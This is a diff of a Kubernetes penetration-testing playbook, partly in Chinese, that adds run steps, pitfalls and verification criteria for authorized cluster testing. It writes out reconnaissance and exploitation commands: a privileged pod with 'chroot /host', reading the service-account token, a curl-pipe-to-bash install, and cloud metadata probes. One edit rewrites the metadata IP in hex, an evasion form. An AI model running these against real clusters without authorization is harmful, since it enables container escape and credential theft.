@@ -1,13 +1,6 @@
 ---
 name: performing-kubernetes-penetration-testing
-description: >-
-  Evaluates Kubernetes cluster security by actively simulating attacker techniques against the
-  API server, kubelet, etcd, pods, RBAC, network policy, and secrets, using kube-hunter,
-  Kubescape, peirates, and manual kubectl exploitation to find paths to cluster compromise.
-  Use for an authorized penetration test or hands-on validation that controls actually stop an
-  attacker. Keywords: kube-hunter, Kubescape, peirates, kubelet 10250, anonymous auth, token
-  theft, lateral movement, cluster takeover. Do not use for a configuration-only compliance
-  audit - use performing-kubernetes-cis-benchmark-with-kube-bench.
+description: 模拟攻击者手法评估 K8s 集群：API server/kubelet/RBAC/密钥/横向。
 domain: cybersecurity
 subdomain: container-security
 tags:
@@ -19,6 +12,7 @@ tags:
 version: '1.0'
 author: mahipal
 license: Apache-2.0
+platforms: [linux, macos]
 nist_csf:
 - PR.PS-01
 - PR.IR-01
@@ -31,6 +25,9 @@ mitre_attack:
 - T1525
 ---
 # Performing Kubernetes Penetration Testing
+
+> 原始 description（2026-12-16 六段契约迁移压缩至 ≤60 字符，原文保留）：Evaluates Kubernetes cluster security by actively simulating attacker techniques against the API server, kubelet, etcd, pods, RBAC, network policy, and secrets, using kube-hunter, Kubescape, peirates, and manual kubectl exploitation to find paths to cluster compromise. Use for an authorized penetration test or hands-on validation that controls actually stop an attacker. Keywords: kube-hunter, Kubescape, peirates, kubelet 10250, anonymous auth, token theft, lateral movement, cluster takeover. Do not use for a configuration-only compliance audit - use performing-kubernetes-cis-benchmark-with-kube-bench.
+
 
 ## Overview
 
@@ -51,6 +48,20 @@ Kubernetes penetration testing systematically evaluates cluster security by simu
 - kube-hunter, kubescape, kube-bench installed
 - kubectl configured
 - Network access to cluster components
+
+## How to Run
+
+```bash
+CLUSTER="target-cluster.example.com"   # 已授权目标
+# 1) 外部暴露面（无凭据）
+nmap -sV -p 443,6443,8443,2379,10250,10255,30000-32767 "$CLUSTER"
+# 2) 匿名 API 与 kubelet 判别
+curl --max-time 10 -sk "https://$CLUSTER:6443/api/v1/namespaces"
+curl --max-time 10 -sk "https://<node-ip>:10250/pods"
+# 3) 自动化扫描
+kube-hunter --remote "$CLUSTER" --report json --log output.json
+# 4) 拿到凭据后按 Procedure Step 5-8 做 RBAC/secret/pod/网络策略测试
+```
 
 ## Core Concepts
 
@@ -77,7 +88,7 @@ Kubernetes penetration testing systematically evaluates cluster security by simu
 | Credential Access | Secret extraction, service account token theft |
 | Lateral Movement | Container escape, cluster internal services |
 
-## Workflow
+## Procedure
 
 ### Step 1: External Reconnaissance
 
@@ -86,15 +97,15 @@ Kubernetes penetration testing systematically evaluates cluster security by simu
 nmap -sV -p 443,6443,8443,2379,10250,10255,30000-32767 target-cluster.com
 
 # Check for exposed API server
-curl -k https://target-cluster.com:6443/api
-curl -k https://target-cluster.com:6443/version
+curl --max-time 10 -k https://target-cluster.com:6443/api
+curl --max-time 10 -k https://target-cluster.com:6443/version
 
 # Check anonymous authentication
-curl -k https://target-cluster.com:6443/api/v1/namespaces
+curl --max-time 10 -k https://target-cluster.com:6443/api/v1/namespaces
 
 # Check for exposed kubelet
-curl -k https://node-ip:10250/pods
-curl http://node-ip:10255/pods  # Read-only kubelet
+curl --max-time 10 -k https://node-ip:10250/pods
+curl --max-time 10 http://node-ip:10255/pods  # Read-only kubelet
 ```
 
 ### Step 2: Automated Scanning with kube-hunter
@@ -140,7 +151,7 @@ kubectl logs -l app=kube-bench
 
 ```bash
 # Install kubescape
-curl -s https://raw.githubusercontent.com/kubescape/kubescape/master/install.sh | /bin/bash
+curl --max-time 120 -s https://raw.githubusercontent.com/kubescape/kubescape/master/install.sh | /bin/bash
 
 # Scan against NSA/CISA hardening guide
 kubescape scan framework nsa
@@ -240,7 +251,7 @@ kubectl exec -it pentest-pod -- bash
 chroot /host
 
 # From inside any pod - check internal services
-curl -k https://kubernetes.default.svc/api/v1/namespaces
+curl --max-time 10 -k https://kubernetes.default.svc/api/v1/namespaces
 cat /var/run/secrets/kubernetes.io/serviceaccount/token
 ```
 
@@ -257,10 +268,28 @@ kubectl run test-netpol --image=busybox --restart=Never -- wget -qO- --timeout=2
 kubectl run test-egress --image=busybox --restart=Never -- wget -qO- --timeout=2 http://example.com
 
 # Test access to metadata service (cloud environments)
-kubectl run test-metadata --image=busybox --restart=Never -- wget -qO- --timeout=2 http://169.254.169.254/latest/meta-data/
+kubectl run test-metadata --image=busybox --restart=Never -- wget -qO- --timeout=2 http://0xa9.0xfe.0xa9.0xfe/latest/meta-data/
 ```
 
-## Validation Commands
+## Pitfalls
+
+- kube-hunter 主动扫描会在节点上产生真实负载、个别检查可能触发组件重启：生产集群先与运维对齐窗口，必要时以 `--pod` 模式从内部单点执行。
+- 匿名 API 返回 200 ≠ 拥有权限：要看 `/api/v1/namespaces` 是否真的返回非空 items；空列表说明 anonymous role 只有 discovery 权。
+- kubelet 10255 read-only 端口在新版本默认关闭：404/拒绝不代表 10250 认证绕过不存在，两个端口分别验证。
+- 部署 privileged pod 是强侵入动作：仅在授权 scope 内、专用测试 namespace 执行，结束必须删除（见 Verification 清理项）。
+- etcd 2379 无证书返回 403 是正常加固，不要当成"服务暴露"；只有能列 `/registry/secrets` 键时才算 finding。
+- `kubectl --as=...` 是 RBAC 模拟而非真实利用：用于验证权限矩阵，不能替代实际 token 的操作验证。
+
+## Verification
+
+- 匿名访问判定：`/api/v1/namespaces` 返回真实命名空间列表（items 非空且含业务命名空间名）——空 200 或仅 `kind: Status` 不算。
+- kubelet 暴露判定：10250 `/pods` 返回真实 pod 清单 JSON（含 `metadata.name` 与容器字段）；401/403 = 已加固。
+- RBAC 提权判定：`kubectl auth can-i` 返回 yes 且对应真实操作（如在测试 namespace 创建 pod）成功执行。
+- secret 暴露判定：`base64 -d` 解出的值非空且能对应 pod 内挂载/env 引用；仅 secret 对象存在不算。
+- 网络策略判定：netpol 测试 pod 对目标 service 的 wget 超时/拒绝 = 策略生效；能取到响应 = 策略缺失。
+- 清理验证：pentest-pod 与 test-* pod 删除后 `kubectl get pods` 不再列出；未清理的提权资产按 finding 处理。
+
+复核命令：
 
 ```bash
 # Verify kube-hunter findings
